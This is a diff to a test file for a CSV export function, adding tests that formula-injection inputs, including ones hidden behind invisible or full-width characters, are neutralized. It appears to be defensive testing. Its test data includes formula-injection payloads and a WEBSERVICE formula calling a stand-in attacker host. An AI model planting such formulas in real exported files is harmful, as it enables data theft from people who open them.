@@ -20,6 +20,14 @@ describe('financeRowsToCsv', () => {
     expect(rows[0]).toBe(quoted);
   });
 
+  it.each([' =1+1', '\u00a0+1', '\ufeff@SUM(A1)', '\n-2+3', '\uff1dcmd'])(
+    'neutralizes a formula behind leading invisible text or in full width %j',
+    (description) => {
+      const { rows } = cells(financeRowsToCsv([{ description, amount: -1 }]));
+      expect(rows[0]).toBe(`"'${description}",-1`);
+    }
+  );
+
   it('neutralizes a formula that continues onto another line', () => {
     const csv = financeRowsToCsv([
       { description: '=WEBSERVICE("https://attacker.example")\nlunch' },
